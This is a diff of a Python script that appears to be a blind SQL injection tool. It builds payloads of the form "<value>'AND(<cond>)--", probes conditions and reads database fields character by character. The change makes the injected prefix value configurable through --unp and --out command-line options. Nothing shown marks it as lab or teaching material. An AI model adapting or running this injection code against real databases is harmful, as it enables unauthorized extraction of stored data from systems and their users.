@@ -40,7 +40,7 @@ FREQ = ([32] + list(range(48, 58)) + list(range(65, 91)) + list(range(97, 123))
 
 
 def payload_len(cond):
-    return len(("100682474'AND(%s)--" % cond).encode('utf-8'))
+    return len(("%s'AND(%s)--" % (UNP, cond)).encode('utf-8'))
 
 
 def probe(cond):
@@ -108,6 +108,14 @@ def read_field(column, pool):
 
 
 def main():
+    global UNP, OUT
+    args = sys.argv[1:]
+    for i, arg in enumerate(args):
+        if arg == '--unp' and i + 1 < len(args):
+            UNP = args[i + 1]
+        if arg == '--out' and i + 1 < len(args):
+            OUT = args[i + 1]
+    pf.UNP = UNP
     started = time.time()
     pf.DEADLINE[0] = started + 220
     open(pf.LOGPATH, 'w').close()
